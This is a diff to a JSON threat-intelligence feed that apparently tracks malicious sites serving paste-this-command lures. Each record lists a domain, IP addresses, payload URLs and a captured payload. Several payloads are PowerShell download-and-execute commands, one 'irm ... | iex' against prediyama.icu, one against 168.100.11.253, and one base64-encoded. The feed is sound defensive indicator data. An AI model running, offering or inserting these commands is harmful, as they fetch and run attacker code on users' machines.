@@ -1,5 +1,37 @@
 [
   {
+    "UrlDomain": "trendcapdigital.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "160.153.0.204"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxsarocv05qu0omlsmd4hnuq",
+    "ScannedAt": "2026-12-18T01:16:07.376000+00:00"
+  },
+  {
+    "UrlDomain": "www.9by9env.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/buEQw25Ig7Blksvw=0e70485b1828d5aa"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/buEQw25Ig7Blksvw=0e70485b1828d5aa' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/buEQw25Ig7Blksvw=0e70485b1828d5aa"
+    ],
+    "ReportId": "cmxsa9wxt05pw0omlcydqc5mb",
+    "ScannedAt": "2026-12-18T01:02:18.652000+00:00"
+  },
+  {
     "UrlDomain": "igamingukraine.com",
     "DeliveryUrl": [
       "prediyama.icu"
@@ -6930,28 +6962,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxmx69yk052v0oml3l5t9re6",
     "ScannedAt": "2026-12-14T06:56:42.895000+00:00"
-  },
-  {
-    "UrlDomain": "arabic-repetitor.ru",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://168.100.11.253:8443/api/1/download.ps1"
-    ],
-    "IP": [
-      "168.100.11.253",
-      "87.236.16.177"
-    ],
-    "Related": [
-      {
-        "IP": "168.100.11.253",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" Ctrl + V...",
-    "ResolvedDownloadUrl": [
-      "https://168.100.11.253:8443/api/1/download.ps1"
-    ],
-    "ReportId": "cmxmkhy4a050l0oml1dkzew12",
-    "ScannedAt": "2026-12-14T01:01:52.549000+00:00"
   }
 ]
